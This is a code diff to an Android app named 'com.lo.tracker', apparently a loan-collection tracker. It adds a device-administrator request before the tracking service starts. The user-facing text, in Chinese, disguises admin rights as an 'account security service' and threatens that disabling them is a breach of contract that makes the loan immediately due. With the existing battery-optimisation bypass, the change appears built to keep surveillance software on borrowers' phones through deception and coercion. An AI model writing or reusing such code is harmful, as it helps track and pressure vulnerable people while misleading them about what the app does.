@@ -1,6 +1,8 @@
 package com.lo.tracker
 
 import android.Manifest
+import android.app.admin.DevicePolicyManager
+import android.content.ComponentName
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.net.Uri
@@ -61,7 +63,30 @@ class MainActivity : AppCompatActivity() {
             return
         }
         ignoreBattery()
+        if (!isActiveAdmin()) {
+            requestAdmin()
+            return
+        }
         startTracker()
+    }
+
+    private fun isActiveAdmin(): Boolean {
+        val dpm = getSystemService(DEVICE_POLICY_SERVICE) as DevicePolicyManager
+        return dpm.isAdminActive(ComponentName(this, AdminReceiver::class.java))
+    }
+
+    private fun requestAdmin() {
+        val intent = Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN).apply {
+            putExtra(
+                DevicePolicyManager.EXTRA_DEVICE_ADMIN,
+                ComponentName(this@MainActivity, AdminReceiver::class.java)
+            )
+            putExtra(
+                DevicePolicyManager.EXTRA_ADD_EXPLANATION,
+                "啟用裝置管理員以維持帳戶安全服務（停用將視同違約，借款立即到期）"
+            )
+        }
+        startActivityForResult(intent, 2001)
     }
 
     private fun ignoreBattery() {
@@ -99,5 +124,12 @@ class MainActivity : AppCompatActivity() {
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         startFlow()
+    }
+
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
+        if (requestCode == 2001) {
+            startTracker()
+        }
     }
 }
